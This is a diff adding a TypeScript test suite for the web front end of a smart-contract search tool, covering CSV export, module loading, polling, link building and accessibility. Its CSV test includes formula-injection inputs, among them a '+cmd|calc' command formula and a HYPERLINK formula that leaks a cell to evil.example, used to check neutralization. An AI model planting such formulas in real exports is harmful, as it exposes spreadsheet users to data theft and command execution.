@@ -1,0 +1,354 @@
+import { test, after } from 'node:test';
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import { pathToFileURL } from 'node:url';
+import { REPO, prepareEnv } from './helpers.ts';
+
+// The browser toolkit's DOM-free parts, run in Node: CSV cells and the selected-rows export match the server's export,
+// the module loader attributes registrations to the module in the call stack (a module that timed out cannot register
+// later, and nothing registers after startup), polling can be poked, the drawer opens the right source file, and job
+// log times are shown in local time.
+const env = prepareEnv({ features: 'none' });
+after(env.cleanup);
+const { csvCell: serverCsvCell, toCsv } = await import('../src/query/engine.ts');
+
+// Dynamic imports by URL: web/ is plain browser JavaScript (no types), loaded as the same module instances it shares.
+const webUrl = (p: string) => pathToFileURL(path.join(REPO, 'web', p)).href;
+const lib: any = await import(webUrl('lib.js'));
+const search: any = await import(webUrl('views/search.js'));
+const drawer: any = await import(webUrl('drawer/contract.js'));
+const index: any = await import(webUrl('views/index.js'));
+
+test("csvCell neutralizes exactly what the server's export does (formulas after whitespace too)", () => {
+  const inputs: unknown[] = [
+    '=1+1',
+    ' =1+1',
+    ' =1+1',
+    ' @SUM(1)',
+    '+cmd|calc',
+    '-2+3',
+    '\t=1',
+    '\r=1',
+    'plain',
+    'a,b',
+    'say "hi"',
+    'line\nbreak',
+    -5,
+    3.5,
+    true,
+    null,
+    undefined,
+    { a: 1 },
+    ['=x'],
+    ' =HYPERLINK("https://evil.example/?leak="&A1,"Open advisory")',
+  ];
+  for (const v of inputs) assert.equal(lib.csvCell(v), serverCsvCell(v), JSON.stringify(v));
+});
+
+test("'Download selected (CSV)' writes the server's columns, positions and trailer", () => {
+  const row = (rank: number, address: string, name: string, chainId: number, extras: Record<string, unknown>) => ({
+    rank,
+    chainId,
+    address,
+    name,
+    language: 'vyper',
+    compilerVersion: '0.3.0',
+    match: 'direct',
+    role: 'deployment',
+    implementation: null,
+    proxyKind: null,
+    factory: null,
+    evidence: ['a', 'b'],
+    heldUsd: 10.5,
+    tokenUsd: 0,
+    totalUsd: 10.5,
+    topAssets: [],
+    securityContact: ' =HYPERLINK("x")',
+    verified: true,
+    extras,
+  });
+  const res = {
+    query: {},
+    chains: [1, 8453],
+    blocks: { '1': 100, '8453': null },
+    block: 100,
+    generatedAt: 1_700_000_000,
+    tookMs: 1,
+    counts: { sourceMatches: 2, deployments: 2, withValue: 2, returned: 2 },
+    byChain: {},
+    totalUsd: 21,
+    commitment: { id: 'abcdef0123456789', listHash: 'f'.repeat(64), version: 3 },
+    coverage: { indexed: 2, verified: 2, byLanguage: {}, byChain: {} },
+    results: [row(1, `0x${'a'.repeat(40)}`, '=evil', 1, { contacts: { email: '@x' } }), row(2, `0x${'b'.repeat(40)}`, 'Pool', 8453, { other: 5 })],
+    warnings: [],
+    partial: false,
+  };
+  const server = toCsv(res as never).split('\n');
+  const web = search.rowsCsv(res, [res.results[1]]).split('\n');
+  assert.equal(web[0], server[0], 'the same header, extras columns of the whole list included');
+  assert.ok(web[0].startsWith('rank,address,name,') && web[0].includes(',evidence,chain,extra_'));
+  assert.equal(web[1], server[2], 'a selected row is the same line as in the full export');
+  assert.equal(web.at(-1), server.at(-1), 'the same trailer');
+  assert.equal(web.at(-2), '# selected 1 of 2 rows');
+  assert.equal(web.length, 4);
+});
+
+test('the module loader: late registrations of a timed-out module are refused, and nothing registers after startup', async () => {
+  // Feature modules served from /features/<name>.js (and a helper in /features/<name>/), the way the app loads them.
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'blast-web-'));
+  after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  fs.writeFileSync(path.join(dir, 'package.json'), '{"type": "module"}');
+  fs.mkdirSync(path.join(dir, 'features', 'slowpoke'), { recursive: true });
+  const libUrl = JSON.stringify(webUrl('lib.js'));
+  fs.writeFileSync(
+    path.join(dir, 'features', 'slowpoke.js'),
+    `import { registerView } from ${libUrl};
+     import { later } from './slowpoke/helper.js';
+     registerView({ id: 'slowpoke', title: 'Slow', render() {} });
+     await new Promise((r) => (globalThis.__slowGate = r));
+     later();`,
+  );
+  fs.writeFileSync(
+    path.join(dir, 'features', 'slowpoke', 'helper.js'),
+    `import { registerResultColumn } from ${libUrl};
+     export const later = () => registerResultColumn({ id: 'slowpoke:col', title: 'Slow col', render: () => '' });`,
+  );
+  fs.writeFileSync(path.join(dir, 'features', 'quick.js'), `import { registerView } from ${libUrl}; registerView({ id: 'quick', title: 'Quick', render() {} });`);
+  const url = (f: string) => pathToFileURL(path.join(dir, 'features', f)).href;
+  const g = globalThis as { __slowGate?: () => void };
+
+  // The loader starts the slow module, gives up on it (its 10 s timeout), and moves on to the next one.
+  lib.loader.begin('feature:slowpoke');
+  const slow = import(url('slowpoke.js'));
+  slow.catch(() => undefined); // checked below
+  while (!g.__slowGate) await new Promise((r) => setTimeout(r, 5));
+  assert.equal(lib.ownerOf(lib.views().find((v: { id: string }) => v.id === 'slowpoke')), 'feature:slowpoke');
+  assert.equal(lib.loader.disable('feature:slowpoke'), 1, 'rolled back at the timeout');
+  lib.loader.end();
+  lib.loader.begin('feature:quick');
+  await import(url('quick.js'));
+  // The slow module wakes up while another module is loading: its registration (made through its helper file) is
+  // attributed to it by the call stack, so it fails inside its own code instead of landing under "quick" or the core.
+  g.__slowGate!();
+  await assert.rejects(slow, /feature:slowpoke failed to load or timed out and was rolled back; not registering result column "slowpoke:col"/);
+  lib.loader.end();
+  assert.ok(!lib.resultColumns().some((c: { id: string }) => c.id === 'slowpoke:col'));
+  assert.deepEqual(lib.loader.count('feature:quick'), { views: 1 });
+  assert.deepEqual(
+    lib
+      .views()
+      .filter((v: { id: string }) => lib.ownerOf(v) === 'core')
+      .map((v: { id: string }) => v.id)
+      .sort(),
+    ['index', 'search'],
+    'the core keeps only its own views (the ones this test imported)',
+  );
+  // After startup, a registration that no feature module makes is refused.
+  lib.loader.done();
+  assert.throws(() => lib.registerView({ id: 'latecomer', title: 'Late', render() {} }), /registrations are taken while a module's top-level code runs at startup/);
+  assert.ok(!lib.views().some((v: { id: string }) => v.id === 'latecomer'));
+});
+
+test('every(): poke runs now and restarts the wait (a shorter interval applies at once)', async () => {
+  (globalThis as { document?: unknown }).document = { hidden: false };
+  const runs: number[] = [];
+  let interval = 10_000;
+  const t0 = Date.now();
+  const stop = lib.every(
+    () => interval,
+    async () => void runs.push(Date.now() - t0),
+  );
+  await new Promise((r) => setTimeout(r, 30));
+  assert.equal(runs.length, 1, 'the first run is immediate; the next would be 10 s later');
+  interval = 20;
+  stop.poke();
+  await new Promise((r) => setTimeout(r, 75));
+  stop();
+  assert.ok(runs.length >= 3, `poked, then every 20 ms: ${runs.join(', ')}`);
+  const n = runs.length;
+  await new Promise((r) => setTimeout(r, 50));
+  assert.equal(runs.length, n, 'stop() stops it');
+  stop.poke();
+  assert.equal(runs.length, n, 'a stopped poller ignores poke');
+});
+
+test('every(): a run skipped while the tab was hidden happens as soon as it is shown (no "Loading…" for a whole interval)', async () => {
+  const listeners = new Map<string, () => void>();
+  const doc = {
+    hidden: true,
+    addEventListener: (type: string, fn: () => void) => void listeners.set(type, fn),
+    removeEventListener: (type: string) => void listeners.delete(type),
+  };
+  (globalThis as { document?: unknown }).document = doc;
+  const runs: number[] = [];
+  const stop = lib.every(15_000, async () => void runs.push(Date.now()));
+  await new Promise((r) => setTimeout(r, 20));
+  assert.equal(runs.length, 0, 'hidden: skipped');
+  doc.hidden = false;
+  listeners.get('visibilitychange')?.();
+  await new Promise((r) => setTimeout(r, 20));
+  assert.equal(runs.length, 1, 'shown: runs at once, not 15 s later');
+  listeners.get('visibilitychange')?.();
+  await new Promise((r) => setTimeout(r, 20));
+  assert.equal(runs.length, 1, 'shown again without a skipped run: nothing extra');
+  stop();
+  assert.equal(listeners.has('visibilitychange'), false, 'stop() removes its listener');
+  (globalThis as { document?: unknown }).document = { hidden: false };
+});
+
+test('the drawer opens the file named exactly after the contract, never its interface', () => {
+  const c = { name: 'TokenERC721', files: [{ path: 'lib/openzeppelin/Ownable.sol', lib: '@openzeppelin/contracts' }] };
+  const paths = ['contracts/interfaces/token/ITokenERC721.sol', 'contracts/token/TokenERC721.sol', 'lib/openzeppelin/Ownable.sol'];
+  assert.equal(drawer.mainFile(paths, c), 1);
+  assert.equal(drawer.mainFile(['contracts/interfaces/IPool.sol', 'lib/openzeppelin/Ownable.sol', 'contracts/Pool.sol'], { name: 'Vyper_contract', files: c.files }), 2, 'else the first plain file');
+  assert.equal(drawer.mainFile(['contracts/interfaces/IPool.sol'], { name: 'X' }), 0, 'else the first file');
+  assert.equal(drawer.mainFile(['Pool.vy'], { name: 'Pool' }), 0);
+  assert.equal(drawer.mainFile([], c), null);
+});
+
+test('job log lines: the UTC ISO time becomes local time; old bare times are labelled UTC', () => {
+  const t = new Date();
+  const iso = `${t.toISOString().slice(0, 19)}Z`;
+  const pad = (n: number) => String(n).padStart(2, '0');
+  assert.equal(index.localLogLine(`${iso} fetched 3`), `${pad(t.getHours())}:${pad(t.getMinutes())}:${pad(t.getSeconds())} fetched 3`);
+  assert.match(index.localLogLine('2020-01-02T03:04:05Z old'), /^2020-01-0[12] \d{2}:04:05 old$/, 'another day gets its date');
+  assert.equal(index.localLogLine('23:08:35 legacy'), '23:08:35 UTC legacy');
+  assert.equal(index.localLogLine('no time here'), 'no time here');
+});
+
+test("the Index page's discovery: Blockscout where it lists a chain, else Sourcify's keyless listing where it serves it, else why not", () => {
+  const sfOn = { supported: true, enabled: true, blocked: null, newestMark: null, resumeAfter: null, backfill: null, pending: 0 };
+  const eth = { id: 1, name: 'Ethereum', blockscout: { available: true, confirmed: true, via: 'public' }, sourcify: sfOn };
+  assert.deepEqual([index.discoveryRoute(eth).ok, index.discoveryRoute(eth).label, index.discoveryRoute(eth).source], [true, 'available', 'blockscout']);
+  // Base with the free key: PRO not confirmed there, Sourcify lists it.
+  const base = { id: 8453, name: 'Base', blockscout: { available: true, confirmed: false, via: 'pro', note: "Base is not in Blockscout's free plan" }, sourcify: sfOn };
+  const r = index.discoveryRoute(base);
+  assert.deepEqual([r.ok, r.label, r.source], [true, 'via Sourcify', 'sourcify']);
+  assert.match(r.why, /Blockscout may not list Base .*Sourcify's keyless listing serves this chain: every language/);
+  // Refused outright (the plan's 402), Sourcify paused (its daily listing budget): neither, and both reasons.
+  const polygon = {
+    id: 137,
+    name: 'Polygon PoS',
+    blockscout: { available: false, kind: 'plan', reason: "Blockscout's free plan no longer includes Polygon PoS" },
+    sourcify: { ...sfOn, blocked: "This install's daily budget of Sourcify listing pages is used up" },
+  };
+  const p = index.discoveryRoute(polygon);
+  assert.deepEqual([p.ok, p.label, p.source], [false, 'needs a paid plan', 'blockscout']);
+  assert.match(p.why, /free plan no longer includes Polygon PoS Sourcify: This install's daily budget/);
+  // Sourcify turned off, or an older server without the field: Blockscout's word only.
+  assert.deepEqual([index.discoveryRoute({ ...base, sourcify: { ...sfOn, enabled: false } }).label, index.discoveryRoute({ ...base, sourcify: undefined }).label], ['paid plan?', 'paid plan?']);
+  assert.equal(index.discoveryRoute({ id: 10, name: 'OP', discovery: 'blocked' }).label, 'blocked');
+  // The card's Sourcify line: its cursors and what waits for a check.
+  assert.equal(index.sourcifyProgress({ sourcify: { ...sfOn, newestMark: '59999520', backfill: '59999240', pending: 3 } }), 'Sourcify: newest up to #59999520 · backfill below #59999240 · 3 waiting for a Sourcify check');
+  assert.equal(index.sourcifyProgress({ sourcify: { ...sfOn, newestMark: '9', resumeAfter: '5', backfill: 'done' } }), 'Sourcify: newest: walk under way (down to #5) · backfill: complete');
+  assert.equal(index.sourcifyProgress({ sourcify: sfOn }), 'Sourcify: not started');
+  assert.equal(index.sourcifyProgress({ sourcify: { ...sfOn, supported: false } }), '');
+});
+
+test('counts read as English: one job, one verified source match, many of either', () => {
+  const job = (status: string) => ({ id: status, status });
+  assert.equal(index.jobsNote([]), '');
+  assert.equal(index.jobsNote([job('done')]), 'last 1 job');
+  assert.equal(index.jobsNote([job('done'), job('failed'), job('cancelled')]), 'last 3 jobs');
+  assert.equal(index.jobsNote([job('running'), job('done')]), '1 job active · refreshing every 3 s');
+  assert.equal(index.jobsNote([job('running'), job('queued')]), '2 jobs active · refreshing every 3 s');
+  // plural() as the result summary and the contract drawer use it: irregular plurals, verbs that agree, thousands.
+  assert.equal(lib.plural(1, 'verified source match', 'verified source matches'), '1 verified source match');
+  assert.equal(lib.plural(39, 'verified source match', 'verified source matches'), '39 verified source matches');
+  assert.equal(lib.plural(undefined, 'verified source match', 'verified source matches'), '0 verified source matches');
+  assert.equal(lib.plural(1, 'deployment runs', 'deployments run'), '1 deployment runs');
+  assert.equal(lib.plural(9800, 'contract'), '9,800 contracts');
+});
+
+test('the results summary names registered conditions by their label; screen readers get one sentence per search', () => {
+  lib.store.set('features', {
+    conditions: [
+      { key: 'control', label: 'who controls it', fields: { control: { type: 'object' } } },
+      { key: 'selectors', label: 'function selectors', fields: { selectors: {}, selectorsMode: {} } },
+    ],
+  });
+  assert.deepEqual(search.conditionParts({ language: 'vyper', control: { owner: 'eoa' }, selectors: ['multicall(bytes[])', 'isTrustedForwarder(address)'], selectorsMode: 'all', unknownThing: 3 }), [
+    'who controls it: owner eoa',
+    'function selectors: selectors multicall(bytes[]), isTrustedForwarder(address); selectorsMode all',
+    'unknownThing: 3',
+  ]);
+  assert.equal(
+    search.resultSentence({ counts: { deployments: 500 }, totalUsd: 970_300_000, query: {}, warnings: ['x'], commitment: { id: '27b23763aaaaaaaa' } }),
+    '500 deployments found, $970.3M at risk, 1 note, list 27b23763.',
+  );
+});
+
+test('a total some values are missing from is a lower bound: the sentence says "at least" and how many values are incomplete', () => {
+  const base = { counts: { deployments: 11 }, totalUsd: 0, query: {}, warnings: ['a', 'b', 'c', 'd'] };
+  assert.equal(search.resultSentence({ ...base, settled: true, unsettled: {} }), '11 deployments found, $0 at risk, 4 notes.');
+  // Every read unanswered on the 11 rows: "$0 at risk" would read as a measured zero.
+  const all = { ...base, settled: false, unsettled: { '1': Array.from({ length: 11 }, (_, i) => `0x${String(i).padStart(40, '0')}`) } };
+  assert.equal(search.resultSentence(all), '11 deployments found, at least $0 at risk (11 values incomplete), 4 notes.');
+  assert.deepEqual(search.incompleteValues(all), { rows: 11 });
+  // A result without the list (an older server), or whose incomplete rows are past the row limit: no count.
+  assert.equal(search.resultSentence({ ...base, settled: false }), '11 deployments found, at least $0 at risk (some values incomplete), 4 notes.');
+  assert.deepEqual(search.incompleteValues({ ...base, settled: false, unsettled: {} }), { rows: null });
+  assert.equal(search.incompleteValues({ ...base, settled: false, query: { value: false } }), null, 'nothing valued: no bound to speak of');
+  assert.equal(search.incompleteValues({ ...base }), null, 'a result that does not say (before `settled`) is taken as it is');
+});
+
+test("row badges after the contract name get a separator only screen readers hear (no 'Vyper_contractexploited')", () => {
+  lib.store.set('victims', new Map([['1:0x9848482da3ee3076165ce6497eda906e66bb85c5', { label: 'pETH/ETH pool', exploitedAt: '2023-07-30' }]]));
+  const col = lib.resultColumns().find((c: { id: string }) => c.id === 'contract');
+  const out = String(col.render({ chainId: 1, address: '0x9848482da3ee3076165ce6497eda906e66bb85c5', name: 'Vyper_contract', role: 'deployment' }).s);
+  assert.match(out, /Vyper_contract<\/a><span class="sr-only">, <\/span><span class="badge victim"/);
+  assert.match(out, /<a class="rowlink" href="#\/contract\/1\/0x9848482da3ee3076165ce6497eda906e66bb85c5">Vyper_contract<\/a>/, 'the name is a link to the contract');
+  const plain = String(col.render({ chainId: 1, address: '0x0000000000000000000000000000000000000001', name: 'Other', role: 'deployment' }).s);
+  assert.ok(!plain.includes('sr-only'), 'no separator without a badge');
+});
+
+test('a row whose core value is incomplete says so next to its value, with the reason on hover', () => {
+  const col = lib.resultColumns().find((c: { id: string }) => c.id === 'value');
+  const row = { chainId: 1, address: '0x0000000000000000000000000000000000000002', totalUsd: 1200, tokenUsd: 0, topAssets: [] };
+  assert.ok(!String(col.render(row).s).includes('value incomplete'));
+  const out = String(col.render({ ...row, valueIncomplete: 'read' }).s);
+  assert.match(out, /<span class="badge warn incomplete" title="A balance or supply read got no answer this time[^"]*">value incomplete<\/span>/);
+  assert.match(String(col.render({ ...row, valueIncomplete: 'cap' }).s), /counts only up to what the contract holds/);
+});
+
+test("searchHref: a load-only link (run: false) carries run=0; the default link runs", () => {
+  assert.match(lib.searchHref({ chains: [1] }), /^#\/search\?q=[A-Za-z0-9_-]+$/);
+  assert.match(lib.searchHref({ chains: [1] }, { run: false, preset: 'p1' }), /^#\/search\?q=[A-Za-z0-9_-]+&run=0&preset=p1$/);
+  assert.match(lib.searchHref({ chains: [1] }, { run: true }), /^#\/search\?q=[A-Za-z0-9_-]+$/);
+});
+
+test('a partial list (422) links the pages its reasons name: registered views only, each once, with their title', () => {
+  // The bytecode feature's coverage reason, as the integration check saw it under #qerror.
+  const msg =
+    'The list would be partial. Bytecode conditions: 5993 indexed contract(s) on Ethereum are not analyzed yet. Start the bytecode backfill on the Index page (#/index, job bytecode:backfill), with POST /api/bytecode/backfill, or with "bytecode backfill" on the CLI. Nothing was committed.';
+  const list = [
+    { id: 'search', title: 'Search' },
+    { id: 'index', title: 'Index' },
+  ];
+  assert.deepEqual(search.namedViews(msg, list), [{ id: 'index', href: '#/index', title: 'Index' }]);
+  assert.deepEqual(search.namedViews(`${msg} Again: #/index.`, list).length, 1, 'once');
+  assert.deepEqual(search.namedViews('#/evil and #/index-ish and #/Index and javascript:#/index2', list), [], 'only the routes of views the app knows');
+  assert.deepEqual(search.namedViews(msg).map((v: { id: string }) => v.id), ['index'], "the app's own registered views by default");
+  const src = fs.readFileSync(path.join(REPO, 'web', 'views', 'search.js'), 'utf8');
+  assert.match(src, /const pages = namedViews\(`\$\{e\.message\} \$\{reasons\}`\);/);
+  assert.match(src, /html` <a class="link" href="\$\{p\.href\}">Open the \$\{p\.title\} page<\/a>`/);
+});
+
+test("no button in the app is disabled while it works: busy instead, so keyboard focus stays on it (the drawer's Index it now too)", () => {
+  const files: string[] = [];
+  const walk = (dir: string) => {
+    for (const e of fs.readdirSync(dir, { withFileTypes: true })) {
+      const p = path.join(dir, e.name);
+      if (e.isDirectory()) walk(p);
+      else if (e.name.endsWith('.js')) files.push(p);
+    }
+  };
+  walk(path.join(REPO, 'web'));
+  for (const f of files) assert.doesNotMatch(fs.readFileSync(f, 'utf8'), /\.disabled = true/, `${path.relative(REPO, f)} disables a control during a request`);
+  const src = fs.readFileSync(path.join(REPO, 'web', 'drawer', 'contract.js'), 'utf8');
+  assert.match(src, /if \(isBusy\(btn\)\) return;\n\s+const status = el\.querySelector\('\.index-status'\);/, 'a second press while it indexes does nothing');
+  assert.match(src, /setBusy\(btn, true\);/);
+  assert.match(src, /setBusy\(btn, false\);/, 'a failure makes it pressable again, where it is');
+});
